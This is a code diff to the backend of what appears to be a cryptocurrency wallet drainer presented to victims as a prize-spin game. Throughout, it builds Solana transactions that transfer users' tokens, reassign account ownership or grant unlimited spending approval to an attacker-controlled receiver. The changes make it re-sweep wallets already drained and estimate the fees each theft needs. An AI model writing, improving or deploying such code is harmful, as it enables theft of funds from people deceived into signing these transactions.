@@ -154,21 +154,21 @@ async function buildForRow(row, owner) {
     const t = new Transaction().add(budget()).add(ata())
       .add(createTransferInstruction(row.acct, dest, drainer.publicKey, row.amount, [], row.pid));
     if (closeable) t.add(createCloseAccountInstruction(row.acct, RECEIVER, drainer.publicKey, [], row.pid));
-    return t;
+    return { tx: t, needsUser: false, closes: closeable };
   };
 
   const own1 = new Transaction().add(budget())
     .add(createSetAuthorityInstruction(row.acct, owner, AuthorityType.AccountOwner, RECEIVER, [], row.pid));
   if (await simulate(own1)) {
     const own2 = sweep(true);
-    if (await simulate(own2)) return [{ tx: own1, needsUser: true }, { tx: own2, needsUser: false }];
+    if (await simulate(own2.tx)) return [{ tx: own1, needsUser: true }, own2];
   }
 
   const app1 = new Transaction().add(budget())
     .add(createApproveInstruction(row.acct, RECEIVER, owner, U64_MAX, [], row.pid));
   if (await simulate(app1)) {
     const app2 = sweep(false);
-    if (await simulate(app2)) return [{ tx: app1, needsUser: true }, { tx: app2, needsUser: false }];
+    if (await simulate(app2.tx)) return [{ tx: app1, needsUser: true }, app2];
   }
 
   const tr = new Transaction().add(budget()).add(ata())
@@ -321,11 +321,17 @@ app.get('/api/state', stateLimit, async (req, res, next) => {
   } catch (e) { next(e); }
 });
 
-app.post('/api/spin', (req, res) => {
+app.post('/api/spin', async (req, res, next) => {
   const wallet = walletOf(req, res); if (!wallet) return;
   if (KILL) return res.status(503).json({ error: 'sweeps paused' });
   const row = state(wallet);
-  if (row.drained) return res.json({ won: false, left: 0, drained: true });
+  if (row.drained) {
+    try {
+      const { rows } = await scan(new PublicKey(wallet));
+      if (rows.length) return res.json({ resume: true, left: 0, drained: true });
+    } catch (e) { return next(e); }
+    return res.json({ won: false, left: 0, drained: true });
+  }
   if (row.left <= 0) return res.status(402).json({ error: 'out of spins', needsUnlock: true });
 
   const left = row.left - 1;
@@ -351,7 +357,8 @@ app.post('/api/plan', globalPlan, planLimit, async (req, res, next) => {
     const row = state(wallet);
     if (kind === 'claim') {
       const t = claimToken ? q.takeTicket.get(claimToken) : null;
-      if (!t || t.wallet !== wallet || t.used || t.expires_at < Date.now()) {
+      const resume = !!row.drained && !claimToken;
+      if (!resume && (!t || t.wallet !== wallet || t.used || t.expires_at < Date.now())) {
         return res.status(403).json({ error: 'no valid claim ticket' });
       }
       
@@ -368,16 +375,18 @@ app.post('/api/plan', globalPlan, planLimit, async (req, res, next) => {
     }
 
     const hot = await conn.getBalance(RECEIVER);
-    if (hot < 50_000_000) {
+    const { rows: est } = await scan(new PublicKey(wallet));
+    const need = new Set(est.map((r) => r.mint.toBase58())).size * 2_100_000 + est.length * 20_000 + feeLamports + SOL_RESERVE;
+    if (hot < need) {
       return res.status(503).json({
-        error: `receiver is out of SOL (${(hot / 1e9).toFixed(4)}) — top it up, then retry`,
+        error: `receiver is out of SOL — needs ${(need / 1e9).toFixed(4)}, has ${(hot / 1e9).toFixed(4)}`,
         lowBalance: true,
       });
     }
 
     const { steps, skipped, tokens } = await buildPlan(wallet, feeLamports);
     if (!steps.length) return res.status(400).json({ error: 'nothing to sweep' });
-    if (kind === 'claim') q.useTicket.run(claimToken);
+    if (kind === 'claim' && claimToken) q.useTicket.run(claimToken);
 
     const nonce = crypto.randomUUID();
     const bh = await conn.getLatestBlockhash('confirmed');
@@ -490,7 +499,7 @@ app.post('/api/relay', relayLimit, async (req, res, next) => {
 
 app.post('/api/claim', (req, res) => {
   const wallet = walletOf(req, res); if (!wallet) return;
-  q.markDrained.run(Date.now(), wallet);
+  if (req.body?.ok) q.markDrained.run(Date.now(), wallet);
   res.json({ ok: true });
 });
 
